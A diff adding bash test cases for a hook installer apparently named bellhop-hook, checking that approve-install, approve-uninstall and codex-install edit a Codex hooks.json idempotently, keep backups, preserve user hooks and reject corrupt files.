+check "approve-install codex: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$HJ'.bellhop-backup-* | wc -l | tr -d ' ')\" = $((CXB+1)) ] && cmp -s '$T/cxa1.json' \"\$(ls '$HJ'.bellhop-backup-* | sort | tail -1)\""
+cp "$HJ" "$T/cxa2.json"; CXB=$(cxbackups "$HJ")
+"$HOOK" approve-install codex >/dev/null 2>&1; rc=$?
+check "approve-install codex twice: exit 4, no byte changed, no new backup" bash -c "[ $rc -eq 4 ] && cmp -s '$HJ' '$T/cxa2.json' && [ $CXB = $(cxbackups "$HJ") ]"
+"$HOOK" codex-install >/dev/null 2>&1; rc=$?
+check "codex-install keeps the await entry and changes no bytes (it stays last)" bash -c "[ $rc -eq 4 ] && cmp -s '$HJ' '$T/cxa2.json'"
+"$HOOK" codex-install >/dev/null 2>&1
+check "codex-install again: still no bytes changed" cmp -s "$HJ" "$T/cxa2.json"
+check "codex-install: ten fast-path entries, one await entry" test "$(cmpj count "$HJ")" = "11" -a "$(awaits "$HJ" ' codex-await')" = "1 PermissionRequest:140"
+"$HOOK" codex-status >"$T/o" 2>&1; rc=$?
+check "codex-status does not count the await entry as an event (10/10 installed, exit 4: no binary)" bash -c "[ $rc -eq 4 ] && grep -q '10/10' '$T/o'"
+sleep 1.1
+"$HOOK" approve-uninstall codex >/dev/null 2>&1; rc=$?
+check "approve-uninstall codex: exit 0, await entry gone, ten fast-path entries remain" test $rc -eq 0 -a "$(awaits "$HJ" ' codex-await')" = "0 " -a "$(cmpj count "$HJ")" = "10"
+check "approve-uninstall codex: back to the previous bytes" cmp -s "$HJ" "$T/cxa1.json"
+cp "$HJ" "$T/cxa3.json"; CXB=$(cxbackups "$HJ")
+"$HOOK" approve-uninstall codex >/dev/null 2>&1; rc=$?
+check "approve-uninstall codex twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$HJ' '$T/cxa3.json' && [ $CXB = $(cxbackups "$HJ") ]"
+sleep 1.1
+"$HOOK" approve-install codex >/dev/null 2>&1
+"$HOOK" codex-uninstall >/dev/null 2>&1; rc=$?
+check "codex-uninstall with an await entry: both gone, user content preserved" test $rc -eq 0 -a "$(awaits "$HJ" ' codex-await')" = "0 " -a "$(cmpj count "$HJ")" = "0"
+check "codex-uninstall with an await entry: user hooks untouched" cmpj same "$HJ" "$T/cx-seed.json"
+"$HOOK" approve-install claude >/dev/null 2>&1
+check "approve-install claude does not touch hooks.json" test "$(awaits "$HJ" ' codex-await')" = "0 "
+rm -rf "${CLAUDE:?}"
+
+# Claude's await and Codex's await are different entries: each uninstall strips only its own.
+"$HOOK" approve-install codex >/dev/null 2>&1
+python3 -I - "$HJ" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1]))
+d["hooks"]["PermissionRequest"].append({"hooks": [{"type": "command", "command": "'/x/bellhop-hook' await", "timeout": 320}]})
+json.dump(d, open(sys.argv[1], "w"))
+PY
+"$HOOK" approve-uninstall codex >/dev/null 2>&1
+check "approve-uninstall codex strips ' codex-await' only, not ' await'" test "$(awaits "$HJ" ' codex-await')" = "0 " -a "$(awaits "$HJ")" = "1 PermissionRequest:320"
+
+echo '{ this is not json' > "$HJ"; cp "$HJ" "$T/cx-broken.json"
+for cmd in approve-install approve-uninstall; do
+  "$HOOK" $cmd codex >"$T/o" 2>&1; rc=$?
+  check "corrupt hooks.json: $cmd codex exits 5" test $rc -eq 5
+  check "corrupt hooks.json: $cmd codex leaves it untouched" cmp -s "$HJ" "$T/cx-broken.json"
+done
+
+# codex-install alone trusts an await entry that is already in hooks.json.
+rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
+"$HOOK" approve-install codex >/dev/null 2>&1   # exit 4: no codex yet, so nothing is trusted
+: > "$TLOG"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" codex-install >/dev/null 2>&1; rc=$?
+check "trust stand-in: codex-install trusts the ten fast-path commands and the await entry (11)" test $rc -eq 0 -a "$(grep -c . "$TLOG")" = "11"
+check "trust stand-in: one of them is the codex-await command" test "$(grep -c "bellhop-hook' codex-await$" "$TLOG")" = "1"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" codex-status >"$T/o" 2>&1; rc=$?
+check "trust stand-in: codex-status exits 0 with the await entry trusted" test $rc -eq 0
+# With a stand-in app-server: trust covers the await entry and the fast path, exit follows the table.
+rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
+: > "$TLOG"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" codex-install >/dev/null 2>&1
+check "trust stand-in: codex-install trusts the ten fast-path commands" test "$(grep -c . "$TLOG")" = "10"
+: > "$TLOG"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" approve-install codex >"$T/o" 2>&1; rc=$?
+check "trust stand-in: approve-install codex exits 0 (trusted)" test $rc -eq 0
+check "trust stand-in: exactly the await command was newly trusted" python3 -I -c "
+lines=open('$TLOG').read().splitlines()
+assert len(lines)==1 and lines[0].startswith(\"'/\") and lines[0].endswith(\"/bellhop-hook' codex-await\"), lines"
+check "trust stand-in: says trusted" grep -q 'trusted' "$T/o"
+: > "$TLOG"
+cp "$CX/config.toml" "$T/cfg-before" 2>/dev/null; cp "$HJ" "$T/hj-before"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" approve-install codex >/dev/null 2>&1; rc=$?
+check "trust stand-in: a repeat exits 0, trusts nothing new, changes no bytes" bash -c "[ $rc -eq 0 ] && [ ! -s '$TLOG' ] && cmp -s '$HJ' '$T/hj-before'"
+BELLHOP_CODEX="$T/fake-codex" FAKE_LOG="$TLOG" "$HOOK" codex-install >/dev/null 2>&1; rc=$?
+check "trust stand-in: codex-install after approve-install: exit 0, await stays trusted (nothing new to trust)" bash -c "[ $rc -eq 0 ] && [ ! -s '$TLOG' ] && cmp -s '$HJ' '$T/hj-before'"
 rm -rf "${CX:?}" "${CLAUDE:?}"
 
 echo "== symlinked config files keep their link"
